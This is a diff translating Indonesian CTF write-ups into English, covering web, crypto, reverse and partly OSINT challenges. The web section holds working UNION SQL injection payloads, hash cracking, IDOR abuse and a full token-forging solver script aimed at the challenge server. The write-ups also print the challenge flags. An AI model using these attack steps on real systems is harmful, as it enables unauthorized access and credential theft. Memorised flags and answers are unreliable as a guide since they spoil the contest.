@@ -7,74 +7,74 @@
 
 ---
 title: "Balaikota"
-ctf: "Cyber Frontier 2026 - Penyisihan Online"
+ctf: "Cyber Frontier 2026 - Online Qualifiers"
 date: 2026-10-31
 category: web
 difficulty: medium
 points: 550
-flag_format: "CF2{web_balaikota_...} (dikembalikan langsung oleh layanan)"
-author: "Tim CF26-FDD02A8E7756"
+flag_format: "CF2{web_balaikota_...} (returned directly by the service)"
+author: "Team CF26-FDD02A8E7756"
 ---
 
 # Balaikota
 
-## Deskripsi Soal
+## Challenge Description
 
-> Satu sesi staf diduga memperoleh akses ke ekspor arsip yang seharusnya terbatas. Rekonstruksi jalur akses dan ambil bukti ekspor terakhir.
+> A staff session is suspected of having obtained access to an archive export that should have been restricted. Reconstruct the access path and retrieve the final export proof.
 >
-> Akses soal: `http://103.196.155.224:8102`  
-> Format jawaban: flag lengkap `CF2{...}`. Target pengujian hanya layanan soal ini.
+> Challenge URL: `http://103.196.155.224:8102`  
+> Answer format: full flag `CF2{...}`. Testing is permitted only against this challenge service.
 
 ---
 
-## Ringkasan Alur Penyelesaian
+## Solution Overview
 
-1. **UNION-based SQL Injection pada `/cari?q=`:** Fitur pencarian arsip tidak melakukan sanitasi maupun parameterisasi pada parameter `q` (SQLite). Menggunakan `UNION SELECT` 3 kolom, kami mengenumerasi `sqlite_master` dan menemukan tabel `audit` yang menyimpan hash kata sandi SHA-256 milik `staf.arsip` beserta lokasi kamus internal (`/static/kamus-kota.txt`).
-2. **Offline Dictionary Cracking & Login Sesi Staf:** Kami mengunduh wordlist `/static/kamus-kota.txt` (8.786 kata) dan mencocokkan hash SHA-256 dari tabel `audit`, menghasilkan plaintext password `tahugimbal13`. Login ke `/login` sebagai `staf.arsip` membuka halaman `/dasbor` yang hanya menampilkan tautan ekspor miliknya sendiri (`/ekspor?id=1`).
-3. **IDOR pada `/ekspor?id=` & Penempaan Service Bearer Token:** Endpoint `/ekspor?id=N` tidak memvalidasi kepemilikan baris terhadap sesi user yang sedang aktif. Mengakses `/ekspor?id=2` ("Ekspor arsip final" milik `akun-arsip`) membocorkan parameter pembuatan token (`key_id`, `audience`, `expiry`, dan `service_secret`). Kami merakit pesan `key_id.audience.expiry`, menandatanganinya dengan `HMAC-SHA256`, dan mengirimkannya sebagai Bearer token ke `/archive/export` untuk mengambil flag.
+1. **UNION-based SQL Injection on `/cari?q=`:** The archive search feature neither sanitizes nor parameterizes the `q` parameter (SQLite). Using a 3-column `UNION SELECT`, we enumerate `sqlite_master` and discover the `audit` table, which stores the SHA-256 password hash of `staf.arsip` along with the path to an internal dictionary (`/static/kamus-kota.txt`).
+2. **Offline Dictionary Cracking & Staff Session Login:** We download the `/static/kamus-kota.txt` wordlist (8,786 words) and match it against the SHA-256 hash from the `audit` table, recovering the plaintext password `tahugimbal13`. Logging in to `/login` as `staf.arsip` opens `/dasbor`, which only displays the user's own export link (`/ekspor?id=1`).
+3. **IDOR on `/ekspor?id=` & Service Bearer Token Forgery:** The `/ekspor?id=N` endpoint fails to validate row ownership against the active user session. Accessing `/ekspor?id=2` ("Ekspor arsip final" owned by `akun-arsip`) leaks the token-generation parameters (`key_id`, `audience`, `expiry`, and `service_secret`). We assemble the `key_id.audience.expiry` message, sign it with `HMAC-SHA256`, and submit it as a Bearer token to `/archive/export` to retrieve the flag.
 
 ---
 
-## Pembahasan Langkah demi Langkah
+## Step-by-Step Walkthrough
 
-### Langkah 1: Eksplorasi Endpoint `/cari` & Eksploitasi UNION SQL Injection
+### Step 1: Exploring the `/cari` Endpoint & Exploiting UNION SQL Injection
 
-Saat mengakses halaman utama layanan Balaikota di `http://103.196.155.224:8102`, tersedia fitur pencarian dokumen publik pada endpoint `/cari?q=`. Ketika kami menguji input tanda kutip tunggal (`q='`), respons halaman berubah dan mengindikasikan bahwa input digabungkan langsung ke dalam string query SQL.
+Upon visiting the main page of the Balaikota service at `http://103.196.155.224:8102`, a public document search feature is available at `/cari?q=`. Testing a single-quote input (`q='`) alters the page response, indicating that user input is concatenated directly into the SQL query string.
 
-Untuk menentukan jumlah kolom yang dikembalikan oleh query `SELECT` asli, kami menguji `UNION SELECT` secara bertahap hingga menemukan bahwa tabel hasil pencarian terdiri dari **3 kolom**:
+To determine the number of columns returned by the original `SELECT` query, we incrementally test `UNION SELECT` payloads until we confirm that the search results table has **3 columns**:
 
 ```text
 nomatch' UNION SELECT 1,2,3-- -
 ```
 
-Hasil injeksi muncul di dalam baris tabel HTML `<tr><td>1</td><td>2</td><td>3</td></tr>`, di mana kolom ke-2 cocok digunakan untuk menampilkan teks hasil ekstraksi database.
+The injected values appear inside an HTML table row `<tr><td>1</td><td>2</td><td>3</td></tr>`, where the second column is suitable for rendering extracted database text.
 
-Selanjutnya kami memeriksa daftar tabel di database SQLite melalui `sqlite_master`:
+Next, we inspect the table definitions in the SQLite database via `sqlite_master`:
 
 ```sql
 nomatch' UNION SELECT 1, group_concat(name || ':' || sql, ' | '), 3 FROM sqlite_master WHERE type='table'-- -
 ```
 
-Selain tabel dokumen `arsip`, terdapat tabel `audit` yang menyimpan riwayat kredensial staf dan catatan internal. Ketika isi tabel `audit` di-dump:
+In addition to the `arsip` document table, there is an `audit` table storing staff credential history and internal notes. Dumping the `audit` table:
 
 ```sql
 nomatch' UNION SELECT 1, username || ':' || hash_kata_sandi || ' (' || catatan || ')', 3 FROM audit-- -
 ```
 
-Server mengembalikan informasi berikut:
+The server returns the following details:
 - **Username:** `staf.arsip`
-- **Hash Kata Sandi (SHA-256):** `b060086d4af2357288c465c338fd2dbbbc4cd6187a19274fdb3794def0cf2a13`
-- **Catatan Audit:** Referensi ke kamus internal di `/static/kamus-kota.txt`
+- **Password Hash (SHA-256):** `b060086d4af2357288c465c338fd2dbbbc4cd6187a19274fdb3794def0cf2a13`
+- **Audit Note:** Reference to an internal dictionary at `/static/kamus-kota.txt`
 
-![Langkah 1 - UNION SQL Injection pada Pencarian Arsip Balaikota](screenshots/balaikota_step1_browser_sqli.png)
+![Step 1 - UNION SQL Injection on Balaikota Archive Search](screenshots/balaikota_step1_browser_sqli.png)
 
 ---
 
-### Langkah 2: Crack Hash SHA-256 dengan Kamus Internal & Login sebagai `staf.arsip`
+### Step 2: Cracking the SHA-256 Hash with the Internal Dictionary & Logging In as `staf.arsip`
 
-Berbekal path `/static/kamus-kota.txt` yang ditemukan di catatan audit, kami mengunduh file kamus tersebut dari server. File berisi 8.786 kandidat kata sandi lokal khas Semarang.
+Using the `/static/kamus-kota.txt` path uncovered in the audit note, we download the dictionary file from the server. It contains 8,786 local Semarang-themed password candidates.
 
-Karena panjang hash `b060086d4af2357288c465c338fd2dbbbc4cd6187a19274fdb3794def0cf2a13` adalah 64 karakter heksadesimal (SHA-256 tanpa salt), kami menjalankan pencocokan offline sederhana:
+Because `b060086d4af2357288c465c338fd2dbbbc4cd6187a19274fdb3794def0cf2a13` is a 64-character hexadecimal string (unsalted SHA-256), we run a simple offline dictionary match:
 
 ```bash
 python3 -c '
@@ -89,50 +89,50 @@ with open("attachments/kamus-kota.txt") as f:
 '
 ```
 
-Hasil pencocokan langsung menemukan kata sandi: **`tahugimbal13`**.
+The lookup immediately recovers the password: **`tahugimbal13`**.
 
-Kami kemudian login ke `/login` menggunakan pasangan kredensial `staf.arsip` : `tahugimbal13`. Setelah berhasil masuk ke `/dasbor`, halaman hanya menampilkan satu item ekspor milik `staf.arsip`, yaitu `/ekspor?id=1`, serta informasi bahwa penarikan bundel arsip akhir dilakukan melalui endpoint `/archive/export` menggunakan otorisasi Bearer token layanan.
+We then log in to `/login` using the credential pair `staf.arsip` : `tahugimbal13`. After reaching `/dasbor`, the page only lists a single export item belonging to `staf.arsip`, namely `/ekspor?id=1`, along with a notice that pulling the final archive bundle is performed via `/archive/export` using a service Bearer token.
 
 ---
 
-### Langkah 3: IDOR pada `/ekspor?id=` & Pembuatan Bearer Token `/archive/export`
+### Step 3: IDOR on `/ekspor?id=` & Forging the `/archive/export` Bearer Token
 
-Ketika kami membuka `/ekspor?id=1`, halaman hanya menampilkan catatan ekspor rutin milik `staf.arsip` tanpa kredensial layanan. Namun, perhatikan bahwa parameter `id=1` berupa integer sekuensial.
+Opening `/ekspor?id=1` only displays a routine export record belonging to `staf.arsip` without any service credentials. However, notice that the `id=1` parameter is a sequential integer.
 
-Kami mencoba mengubah nilai parameter `id` (`id=2`, `id=3`, `id=4`, `id=5`) menggunakan sesi cookie `staf.arsip` yang sama. Ternyata backend hanya memeriksa apakah user sudah login, tanpa memeriksa apakah record ekspor tersebut milik `staf.arsip` (**Insecure Direct Object Reference / IDOR**):
+We test incrementing the `id` parameter (`id=2`, `id=3`, `id=4`, `id=5`) using the same `staf.arsip` session cookie. It turns out the backend only verifies that the user is authenticated, without checking whether the requested export record belongs to `staf.arsip` (**Insecure Direct Object Reference / IDOR**):
 
-- **`/ekspor?id=2` ("Ekspor arsip final", pemilik: `akun-arsip`):** Membocorkan kredensial pembuatan token layanan yang masih aktif:
+- **`/ekspor?id=2` ("Ekspor arsip final", owner: `akun-arsip`):** Leaks active service token-generation credentials:
   - `key_id`: `balai-arsip-01`
   - `audience`: `arsip-balaikota`
-  - `expiry`: `2026-11-01` (masih berlaku saat kompetisi berlangsung)
-  - `service_secret`: secret HMAC layanan
-- **`/ekspor?id=5`:** Merupakan pengecoh (*decoy*) karena memiliki tanggal kedaluwarsa `expiry: 2025-01-01` yang akan ditolak oleh verifikator `/archive/export`.
+  - `expiry`: `2026-11-01` (still valid during the competition)
+  - `service_secret`: service HMAC secret
+- **`/ekspor?id=5`:** Acts as a *decoy* because it has an expired date (`expiry: 2025-01-01`) that is rejected by the `/archive/export` verifier.
 
-![Langkah 2 - Crack SHA-256 dan Enumerasi IDOR pada Endpoint Ekspor](screenshots/balaikota_step2_terminal_crack_idor.png)
+![Step 2 - SHA-256 Cracking and IDOR Enumeration on the Export Endpoint](screenshots/balaikota_step2_terminal_crack_idor.png)
 
-Sesuai spesifikasi format token layanan pada halaman detail ekspor, token dibentuk dari:
+According to the service token specification shown on the export detail page, the token is constructed as:
 
 ```text
-pesan = "{key_id}.{audience}.{expiry}"
-token = base64url_nopad(pesan) + "." + hex(HMAC-SHA256(service_secret, pesan))
+message = "{key_id}.{audience}.{expiry}"
+token = base64url_nopad(message) + "." + hex(HMAC-SHA256(service_secret, message))
 ```
 
-Setelah token dirakit dari parameter `id=2` dan dikirimkan pada header `Authorization: Bearer <token>` ke `GET /archive/export`, layanan memvalidasi signature serta masa berlaku token, lalu mengembalikan flag.
+Once the token is assembled from the `id=2` parameters and sent in the `Authorization: Bearer <token>` header to `GET /archive/export`, the service validates the signature and expiration date, then returns the flag.
 
 ---
 
-## Skrip Solver Otomatis (`solve-balaikota.py`)
+## Automated Solver Script (`solve-balaikota.py`)
 
-Jalankan dari folder `writeup/` (dengan berkas kamus di `attachments/kamus-kota.txt`):
+Run from the `writeup/` directory (with the dictionary file at `attachments/kamus-kota.txt`):
 
 ```bash
 python3 -I solve-balaikota.py
 ```
 
 ```python
-"""Solver untuk Balaikota (Web Security, CF2026).
-Target: http://103.196.155.224:8102 (layanan soal resmi; satu-satunya target yang sah).
-Hanya memakai pustaka standar (urllib)."""
+"""Solver for Balaikota (Web Security, CF2026).
+Target: http://103.196.155.224:8102 (official challenge service; sole authorized target).
+Uses standard library only (urllib)."""
 import base64
 import hashlib
 import hmac
@@ -160,8 +160,8 @@ def post(path, data):
     return opener.open(req, timeout=10)
 
 
-# 1. SQL injection UNION-based pada /cari?q= (SQLite, 3 kolom) untuk membaca
-#    tabel audit: hash kata sandi staf.arsip + lokasi kamus internal.
+# 1. UNION-based SQL injection on /cari?q= (SQLite, 3 columns) to read the
+#    audit table: staf.arsip password hash + internal dictionary location.
 def sqli(select_expr):
     q = f"nomatch' UNION SELECT 1,({select_expr}),3-- -"
     html = get("/cari?" + urllib.parse.urlencode({"q": q}))
@@ -173,7 +173,7 @@ target_hash = sqli(
 )
 print("hash staf.arsip (dari tabel audit):", target_hash)
 
-# 2. Crack offline: SHA-256 polos atas setiap entri kamus.
+# 2. Offline crack: plain SHA-256 over each dictionary entry.
 with open(KAMUS, encoding="utf-8", errors="ignore") as f:
     password = next(
         w for w in (line.strip() for line in f)
@@ -181,13 +181,13 @@ with open(KAMUS, encoding="utf-8", errors="ignore") as f:
     )
 print("password staf.arsip:", password)
 
-# 3. Login sah sebagai staf.arsip -> dapat sesi.
+# 3. Legitimate login as staf.arsip -> obtain session.
 post("/login", {"username": "staf.arsip", "password": password})
 print("dasbor:", get("/dasbor").strip())
 
-# 4. IDOR pada /ekspor?id=N: dasbor hanya menampilkan ekspor milik sendiri (id=1),
-#    tetapi endpoint tidak memeriksa kepemilikan. id=2 ("Ekspor arsip final") milik
-#    akun-arsip, bukan staf.arsip -- ini jalur akses tak sah yang dimaksud soal.
+# 4. IDOR on /ekspor?id=N: the dashboard only lists the user's own export (id=1),
+#    but the endpoint does not check ownership. id=2 ("Ekspor arsip final") belongs to
+#    akun-arsip, not staf.arsip -- this is the unintended access path targeted by the challenge.
 ekspor2 = get("/ekspor?id=2")
 print("--- ekspor id=2 ---")
 print(ekspor2)
@@ -197,7 +197,7 @@ audience = re.search(r"audience:\s*(\S+)", ekspor2).group(1)
 expiry = re.search(r"expiry:\s*(\S+)", ekspor2).group(1)
 secret = re.search(r"service_secret:\s*(\S+)", ekspor2).group(1)
 
-# 5. Buat token: base64url(key_id.audience.expiry) + "." + hex(HMAC-SHA256(secret, pesan))
+# 5. Forge token: base64url(key_id.audience.expiry) + "." + hex(HMAC-SHA256(secret, pesan))
 pesan = f"{key_id}.{audience}.{expiry}"
 b64 = base64.urlsafe_b64encode(pesan.encode()).decode().rstrip("=")
 sig = hmac.new(secret.encode(), pesan.encode(), hashlib.sha256).hexdigest()
@@ -207,9 +207,9 @@ flag = get("/archive/export", headers={"Authorization": f"Bearer {token}"}).stri
 print("flag:", flag)
 ```
 
-![Langkah 3 - Output Eksekusi Solver Balaikota](screenshots/balaikota_step3_terminal_solver.png)
+![Step 3 - Balaikota Solver Execution Output](screenshots/balaikota_step3_terminal_solver.png)
 
-Output eksekusi:
+Execution output:
 
 ```text
 hash staf.arsip (dari tabel audit): b060086d4af2357288c465c338fd2dbbbc4cd6187a19274fdb3794def0cf2a13
@@ -231,26 +231,26 @@ CF2{web_balaikota_f33ebf1ecd0c30002800}
 
 ---
 title: "Bandeng Presto"
-ctf: "Cyber Frontier 2026 - Penyisihan Online"
+ctf: "Cyber Frontier 2026 - Online Qualifiers"
 date: 2026-10-31
 category: cryptography
 difficulty: hard
 points: 500
-flag_format: "CF2{bandeng_presto_<24 hex pertama SHA256(plaintext)>}"
-author: "Tim CF26-FDD02A8E7756"
+flag_format: "CF2{bandeng_presto_<first 24 hex chars of SHA256(plaintext)>}"
+author: "Team CF26-FDD02A8E7756"
 ---
 
 # Bandeng Presto
 
-## Ringkasan
+## Summary
 
-Arsip `BP-POOL` (`archive.enc`) dienkripsi dengan keystream `SHA-256(secret || counter32be)` dan diautentikasi menggunakan `HMAC-SHA256`. Kunci `secret` dibagi ke dalam 5 kapsul (`device-shares.csv`) menggunakan *Shamir's Secret Sharing* threshold 2-of-5 pada medan hingga $GF(2^8)$. Dengan mengecek commitment SHA-256 tiap baris di terminal, kita menemukan bahwa kapsul `BP-04` ($x=4$) rusak/tidak valid. Selanjutnya kita memulihkan `secret` 16-byte dari kapsul yang sah, memverifikasi `HMAC-SHA256` menggunakan `openssl`, menurunkan blok pertama keystream (`counter = 0`), dan meng-XOR ciphertext hingga memperoleh plaintext `BP-POOL|R-73|restore=complete`.
+The `BP-POOL` archive (`archive.enc`) is encrypted with the keystream `SHA-256(secret || counter32be)` and authenticated using `HMAC-SHA256`. The `secret` key is split across 5 shares (`device-shares.csv`) using a 2-of-5 *Shamir's Secret Sharing* scheme over the finite field $GF(2^8)$. By checking the SHA-256 commitment of each row in the terminal, we identify that share `BP-04` ($x=4$) is corrupted/invalid. Next, we recover the 16-byte `secret` from the valid shares, verify the `HMAC-SHA256` tag using `openssl`, derive the first keystream block (`counter = 0`), and XOR the ciphertext to obtain the plaintext `BP-POOL|R-73|restore=complete`.
 
-## Solusi
+## Solution
 
-### Langkah 1: Baca Spesifikasi & Isi Berkas
+### Step 1: Read the Specification & Inspect the Files
 
-Kita periksa ketiga berkas di dalam arsip lampiran (`recovery-spec.txt`, `device-shares.csv`, dan `archive.enc`):
+We inspect the three files inside the challenge archive (`recovery-spec.txt`, `device-shares.csv`, and `archive.enc`):
 
 ```bash
 $ cat recovery-spec.txt
@@ -285,9 +285,9 @@ $ cat archive.enc
 }
 ```
 
-### Langkah 2: Cek Commitment Provisioning Tiap Kapsul
+### Step 2: Verify Each Share's Provisioning Commitment
 
-Sesuai aturan pada `recovery-spec.txt`, nilai commitment dihitung dari `SHA-256(ASCII(x) + ":" + raw_y_bytes)`. Kita uji kelima baris pada `device-shares.csv` langsung di terminal menggunakan `xxd -r -p` dan `sha256sum`:
+Following the specification in `recovery-spec.txt`, the commitment is computed as `SHA-256(ASCII(x) + ":" + raw_y_bytes)`. We test all five rows of `device-shares.csv` directly in the terminal using `xxd -r -p` and `sha256sum`:
 
 ```bash
 $ while IFS=, read -r dev x hex comm; do
@@ -305,26 +305,26 @@ BP-04 (x=4): INVALID (calc=64a3df8972fbe723c94dfbdc3c93f0f6ed7a6ef1ebbc189d20205
 BP-05 (x=5): VALID   (bf6e571f878c4f655190983a7f55e9f8c71d0486bbf3955d86d4978be6f6ad82)
 ```
 
-Terlihat bahwa **`BP-04` ($x=4$) tidak cocok** dengan commitment-nya dan harus ditolak, sementara `BP-01` ($x=1$), `BP-02` ($x=2$), `BP-03` ($x=3$), dan `BP-05` ($x=5$) valid.
+Clearly, **`BP-04` ($x=4$) fails** its commitment check and must be rejected, whereas `BP-01` ($x=1$), `BP-02` ($x=2$), `BP-03` ($x=3$), and `BP-05` ($x=5$) are valid.
 
-### Langkah 3: Pulihkan `secret` 16-Byte di $GF(2^8)$
+### Step 3: Recover the 16-Byte `secret` over $GF(2^8)$
 
-Karena skema menggunakan *Shamir's Secret Sharing* threshold 2-of-5, setiap byte rahasia $s$ disandikan dengan polinomial derajat-1 di atas $GF(2^8)$:
+Since the scheme uses a 2-of-5 *Shamir's Secret Sharing* threshold, each secret byte $s$ is encoded with a degree-1 polynomial over $GF(2^8)$:
 $$f(x) = s \oplus (a \cdot x)$$
 
-Pada titik $x=1$ (`BP-01`) dan $x=2$ (`BP-02`):
+At points $x=1$ (`BP-01`) and $x=2$ (`BP-02`):
 - $y_1 = f(1) = s \oplus a$
 - $y_2 = f(2) = s \oplus (2 \cdot a)$
 
-Menariknya, karena di medan karakteristik 2 berlaku penjumlahan sebagai XOR ($1 \oplus 2 = 3$), maka nilai pada titik $x=3$ (`BP-03`, yang juga valid) memenuhi sifat distributif:
+Conveniently, because addition in characteristic-2 fields is XOR ($1 \oplus 2 = 3$), the value at $x=3$ (`BP-03`, which is also valid) satisfies the distributive property:
 $$y_3 = f(3) = s \oplus ((1 \oplus 2) \cdot a) = s \oplus a \oplus (2 \cdot a)$$
 
-Akibatnya, tanpa perlu menghitung invers perkalian polinomial `0x11B`, jika kita meng-XOR nilai $y_1$, $y_2$, dan $y_3$ secara langsung, suku $a$ dan $2 \cdot a$ saling menghilangkan:
+Consequently, without even computing multiplicative inverses modulo the `0x11B` polynomial, XORing $y_1$, $y_2$, and $y_3$ directly cancels out both $a$ and $2 \cdot a$:
 $$y_1 \oplus y_2 \oplus y_3 = (s \oplus a) \oplus (s \oplus 2a) \oplus (s \oplus a \oplus 2a) = s$$
 
-*(Atau jika hanya menggunakan 2 kapsul minimum $x=1$ dan $x=2$ dengan polinomial `0x11B`, di mana $y_1 \oplus y_2 = 3 \cdot a \implies a = (y_1 \oplus y_2) \cdot 3^{-1}$ lalu $s = y_1 \oplus a$, hasilnya pun identik).*
+*(Alternatively, using only the minimum 2 shares $x=1$ and $x=2$ under `0x11B`, where $y_1 \oplus y_2 = 3 \cdot a \implies a = (y_1 \oplus y_2) \cdot 3^{-1}$ and $s = y_1 \oplus a$, yields the exact same result).*
 
-Kita hitung nilai `secret` 16-byte tersebut:
+We compute the 16-byte `secret`:
 
 ```bash
 $ python3 -c "
@@ -336,27 +336,27 @@ print(bytes(a ^ b ^ c for a, b, c in zip(y1, y2, y3)).hex())
 9b70e31c55a2d84f10c6397e2a8b4d61
 ```
 
-Diperoleh kunci `secret`: **`9b70e31c55a2d84f10c6397e2a8b4d61`**.
+This yields the `secret` key: **`9b70e31c55a2d84f10c6397e2a8b4d61`**.
 
-### Langkah 4: Verifikasi HMAC-SHA256 & Dekripsi `archive.enc`
+### Step 4: Verify HMAC-SHA256 & Decrypt `archive.enc`
 
-Sebelum mendekripsi `ciphertext_hex` (`62fbd1d047274b1daaf09d01d0e35dd98da05100f9364f1b13412a4e5c`, panjang 30 byte), kita verifikasi terlebih dahulu nilai `HMAC-SHA256`-nya menggunakan `openssl`:
+Before decrypting `ciphertext_hex` (`62fbd1d047274b1daaf09d01d0e35dd98da05100f9364f1b13412a4e5c`, 30 bytes long), we first verify its `HMAC-SHA256` tag using `openssl`:
 
 ```bash
 $ printf "62fbd1d047274b1daaf09d01d0e35dd98da05100f9364f1b13412a4e5c" | xxd -r -p | openssl dgst -sha256 -mac HMAC -macopt hexkey:9b70e31c55a2d84f10c6397e2a8b4d61
 SHA2-256(stdin)= 70ccdec8e3c1ca94989a188e9974c2022ec96c037ab48d9dc626164e35291e56
 ```
 
-Hasilnya **cocok 100%** dengan field `"hmac_sha256"` pada `archive.enc`.
+The output is a **100% match** with the `"hmac_sha256"` field in `archive.enc`.
 
-Selanjutnya, karena panjang ciphertext hanya 30 byte ($\le 32$ byte), kita hanya membutuhkan 1 blok keystream (`counter = 0`, yaitu 4 byte big-endian `00000000`):
+Next, since the ciphertext is only 30 bytes ($\le 32$ bytes), we only need 1 keystream block (`counter = 0`, i.e., 4-byte big-endian `00000000`):
 
 ```bash
 $ printf "9b70e31c55a2d84f10c6397e2a8b4d6100000000" | xxd -r -p | sha256sum
 20abfc8008680761f8ddaa32ac9138aaf9cf2365c4552076632d4f3a3900d2b6  -
 ```
 
-Terakhir, kita XOR `ciphertext` dengan 30 byte pertama dari keystream tersebut, lalu hitung 24 karakter pertama dari SHA-256 plaintext-nya:
+Finally, we XOR `ciphertext` with the first 30 bytes of that keystream and compute the first 24 hex characters of the plaintext's SHA-256 digest:
 
 ```bash
 $ python3 -c "
@@ -380,26 +380,26 @@ CF2{bandeng_presto_934e1e05dfaccf58f01482c3}
 
 ---
 title: "Gereja Blenduk"
-ctf: "Cyber Frontier 2026 - Penyisihan Online"
+ctf: "Cyber Frontier 2026 - Online Qualifiers"
 date: 2026-10-31
 category: reverse
 difficulty: medium
 points: 300
 flag_format: "CF2{rev_gereja_blenduk_...}"
-author: "Tim CF26-FDD02A8E7756"
+author: "Team CF26-FDD02A8E7756"
 ---
 
 # Gereja Blenduk
 
-## Ringkasan
+## Summary
 
-Validator `runtime.py` menerima input `serial` sepanjang 8 karakter ASCII, memetakan setiap byte secara affine modulo 256 ($v_j = (197 \cdot s_j + 31) \bmod 256$), lalu memvalidasi vektor $v$ terhadap sistem 8 persamaan linear modulo 257 yang disimpan di dalam `program.bin`. Karena 257 adalah bilangan prima, kita dapat menyelesaikan sistem matriks $8 \times 8$ tersebut di atas medan $\mathbb{Z}_{257}$ menggunakan eliminasi Gauss untuk mendapatkan $v$, membalikkan transformasi affine modulo 256 untuk mendapatkan serial **`YLpaZdJg`**, lalu menjalankan `python3 runtime.py YLpaZdJg` untuk membuka `vault.json`.
+The `runtime.py` validator accepts an 8-character ASCII `serial`, applies an affine byte-wise mapping modulo 256 ($v_j = (197 \cdot s_j + 31) \bmod 256$), and then checks the resulting vector $v$ against a system of 8 linear equations modulo 257 stored in `program.bin`. Since 257 is prime, we can solve this $8 \times 8$ linear system over $\mathbb{Z}_{257}$ via Gaussian elimination to recover $v$, invert the affine transformation modulo 256 to obtain the serial **`YLpaZdJg`**, and run `python3 runtime.py YLpaZdJg` to unlock `vault.json`.
 
-## Solusi
+## Solution
 
-### Langkah 1: Analisis `runtime.py` & Struktur `program.bin`
+### Step 1: Analyzing `runtime.py` & the Structure of `program.bin`
 
-Kita periksa isi berkas `runtime.py`, `vault.json`, dan ukuran `program.bin`:
+We examine the contents of `runtime.py`, `vault.json`, and the structure of `program.bin`:
 
 ```bash
 $ cat runtime.py
@@ -423,22 +423,22 @@ $ cat vault.json
 }
 ```
 
-Dari kode `runtime.py` di atas, alur validasinya terdiri dari 3 tahap:
-1. **Unpack `program.bin`:** Setelah melewati 4 byte header `BLV5`, 144 byte sisanya di-unpack sebagai 72 bilangan `uint16` little-endian (`a = struct.unpack('<72H', b[4:])`).
-2. **Transformasi Affine per Karakter:** Setiap byte `s[j]` ($0 \le j < 8$) diubah menjadi:
+From `runtime.py` above, the validation flow consists of 3 stages:
+1. **Unpack `program.bin`:** After skipping the 4-byte `BLV5` header, the remaining 144 bytes are unpacked as 72 little-endian `uint16` integers (`a = struct.unpack('<72H', b[4:])`).
+2. **Per-Character Affine Transformation:** Each byte `s[j]` ($0 \le j < 8$) is transformed into:
    $$v_j = (197 \cdot s_j + 31) \bmod 256$$
-3. **Pemeriksaan Sistem Linear Modulo 257:** Vektor $v = (v_0, \dots, v_7)$ harus memenuhi 8 persamaan linear:
-   $$\sum_{j=0}^{7} a_{8i + j} \cdot v_j \equiv a_{64 + i} \pmod{257} \quad \text{untuk } i = 0, \dots, 7$$
-   Artinya, `a[0:64]` adalah matriks $8 \times 8$ dan `a[64:72]` adalah vektor hasil di sebelah kanan persamaan.
+3. **Linear System Verification Modulo 257:** The vector $v = (v_0, \dots, v_7)$ must satisfy 8 linear equations:
+   $$\sum_{j=0}^{7} a_{8i + j} \cdot v_j \equiv a_{64 + i} \pmod{257} \quad \text{for } i = 0, \dots, 7$$
+   That is, `a[0:64]` forms an $8 \times 8$ matrix and `a[64:72]` is the right-hand side result vector.
 
-### Langkah 2: Eliminasi Gauss Modulo 257 & Invers Affine Modulo 256
+### Step 2: Gaussian Elimination Modulo 257 & Affine Inversion Modulo 256
 
-Untuk memulihkan `serial` (`s`):
-1. Selesaikan persamaan matriks $A \cdot v \equiv b \pmod{257}$ menggunakan eliminasi Gauss dengan invers modular `pow(pivot, -1, 257)`.
-2. Karena $\gcd(197, 256) = 1$, balikkan persamaan $v_j \equiv 197 \cdot s_j + 31 \pmod{256}$ dengan mengalikan terhadap invers modular dari $197 \bmod 256$:
+To recover `serial` (`s`):
+1. Solve the matrix equation $A \cdot v \equiv b \pmod{257}$ using Gaussian elimination with modular inverses `pow(pivot, -1, 257)`.
+2. Since $\gcd(197, 256) = 1$, invert $v_j \equiv 197 \cdot s_j + 31 \pmod{256}$ by multiplying by the modular inverse of $197 \bmod 256$:
    $$s_j = (v_j - 31) \cdot 197^{-1} \bmod 256$$
 
-Kita jalankan perhitungan tersebut di terminal:
+We execute this computation in the terminal:
 
 ```bash
 $ python3 -c "
@@ -463,9 +463,9 @@ v     : [156, 155, 79, 196, 97, 19, 17, 98]
 serial: YLpaZdJg
 ```
 
-### Langkah 3: Buka Vault Menggunakan `runtime.py`
+### Step 3: Unlock the Vault Using `runtime.py`
 
-Setelah memperoleh serial **`YLpaZdJg`**, kita jalankan langsung `runtime.py` dengan argumen serial tersebut untuk mendekripsi `vault.json`:
+After obtaining the serial **`YLpaZdJg`**, we pass it directly to `runtime.py` to decrypt `vault.json`:
 
 ```bash
 $ python3 runtime.py YLpaZdJg
@@ -482,26 +482,26 @@ CF2{rev_gereja_blenduk_de2fe1fb3466b18bfaaa}
 
 ---
 title: "Goa Kreo"
-ctf: "Cyber Frontier 2026 - Penyisihan Online"
+ctf: "Cyber Frontier 2026 - Online Qualifiers"
 date: 2026-10-31
 category: osint
 difficulty: medium
 points: 250
-flag_format: "CF2{osint_goa_kreo_<24 karakter pertama SHA256(teks)>}"
-author: "Tim CF26-FDD02A8E7756"
+flag_format: "CF2{osint_goa_kreo_<first 24 hex chars of SHA256(text)>}"
+author: "Team CF26-FDD02A8E7756"
 ---
 
 # Goa Kreo
 
-## Ringkasan
+## Summary
 
-Berdasarkan `review.txt` dan `schema.txt`, kita menelusuri reservasi **`BK-5819`** yang mulai pada `12 Oktober 2026 00.20 WIB` (**`2026-10-11T17:20:00Z`**) di jalur **`GA`** dengan akun pemandu **`@gerbang_senja`**. Melalui pencocokan interval waktu efektif `[from_utc, until_utc_exclusive)` pada arsip CSV, diperoleh **`UID=G0721`**, **`LISENSI_EFEKTIF=LIC-829`**, **`VISIT=0741`**, dan **`TEAM=TM-KRO`**. String `G0721|LIC-829|TM-KRO|0741|2026-10-11T17:20:00Z` menghasilkan hash SHA-256 dengan 24 karakter pertama `74f570cc8952455187961ebf`.
+Based on `review.txt` and `schema.txt`, we trace reservation **`BK-5819`**, which started on `12 Oktober 2026 00.20 WIB` (**`2026-10-11T17:20:00Z`**) on route **`GA`** with guide account **`@gerbang_senja`**. By matching effective half-open time intervals `[from_utc, until_utc_exclusive)` across the CSV archives, we obtain **`UID=G0721`**, **`LISENSI_EFEKTIF=LIC-829`**, **`VISIT=0741`**, and **`TEAM=TM-KRO`**. The string `G0721|LIC-829|TM-KRO|0741|2026-10-11T17:20:00Z` yields a SHA-256 hash whose first 24 hex characters are `74f570cc8952455187961ebf`.
 
-## Solusi
+## Solution
 
-### Langkah 1: Baca Petunjuk Awal (`review.txt` & `schema.txt`)
+### Step 1: Read the Initial Clues (`review.txt` & `schema.txt`)
 
-Kita baca `review.txt` dan aturan relasi tabel pada `schema.txt`, lalu cek data awal reservasi `BK-5819` di `bookings.csv`:
